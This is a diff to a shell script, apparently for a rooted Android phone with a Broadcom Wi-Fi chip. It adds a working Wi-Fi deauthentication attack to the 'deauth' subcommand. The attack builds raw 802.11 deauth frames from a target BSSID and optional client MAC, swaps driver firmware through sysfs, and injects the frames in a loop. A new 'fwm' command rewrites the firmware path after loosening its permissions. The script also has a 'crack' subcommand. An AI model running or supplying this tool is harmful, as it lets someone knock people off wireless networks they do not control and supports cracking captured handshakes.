@@ -20,12 +20,34 @@ case "$1" in
     ls -la "$OUT"
     ;;
   deauth)
-    BSSID="$2"; N="${3:-20}"
-    for i in $(seq 1 "$N"); do
-      $BIN inject "c00000000000ffffffffffff889e968ac70e889e968ac70e00000700" >/dev/null 2>&1
-      sleep 0.1
-    done
-    echo "deauth sent: $N"
+    BSSID="$2"; A3="$3"; N=20; CLIENT=""
+    case "$A3" in
+      [0-9]*) N="$A3" ;;
+      ??:*) CLIENT="$A3" ;;
+    esac
+    [ -n "$4" ] && N="$4"
+    B=$(echo "$BSSID" | tr -d ':')
+    if [ -n "$CLIENT" ]; then DA=$(echo "$CLIENT" | tr -d ':'); else DA=ffffffffffff; fi
+    HX="c0000000${DA}${B}${B}00000700"
+    echo "deauth: bssid=$B ssid_hex=$HX n=$N"
+    chmod 666 /sys/module/dhd/parameters/firmware_path 2>/dev/null
+    echo -n bcmdhd_sta.bin > /sys/module/dhd/parameters/firmware_path
+    /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+    sleep 2
+    /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+    sleep 8
+    /system/bin/ip link set wlan0 up >/dev/null 2>&1
+    FW=$(cat /sys/module/dhd/parameters/info_string 2>/dev/null | grep -o '18\.[0-9.]*' | head -1)
+    echo "fw=$FW"
+    i=0
+    while [ "$i" -lt "$N" ]; do $BIN inject "$HX" >/dev/null 2>&1; i=$((i+1)); sleep 0.1; done
+    echo "sent $N"
+    echo -n bcmdhd_mon.bin > /sys/module/dhd/parameters/firmware_path
+    /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+    sleep 2
+    /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+    sleep 6
+    echo "restored $(cat /sys/module/dhd/parameters/info_string | grep -o '18\.[0-9.]*' | head -1)"
     ;;
   crack)
     CAP="$2"; BSSID="$3"
@@ -53,6 +75,18 @@ case "$1" in
     ;;
   sys)
     id; cat /proc/self/status 2>/dev/null | grep -E 'CapEff|CapBnd'; cat /proc/self/attr/current
+    ;;
+  fwm)
+    V="$2"
+    echo "arg='$V'"
+    chmod 666 /sys/module/dhd/parameters/firmware_path 2>&1
+    if [ -n "$V" ]; then echo -n "$V" > /sys/module/dhd/parameters/firmware_path; else echo -n "" > /sys/module/dhd/parameters/firmware_path; fi
+    /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+    sleep 2
+    /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+    sleep 8
+    echo "path=$(cat /sys/module/dhd/parameters/firmware_path)"
+    cat /sys/module/dhd/parameters/info_string 2>/dev/null | tail -2
     ;;
   fw)
     cat /sys/module/dhd/parameters/firmware_path 2>&1; echo; cat /sys/module/dhd/parameters/info_string 2>&1 | tail -2
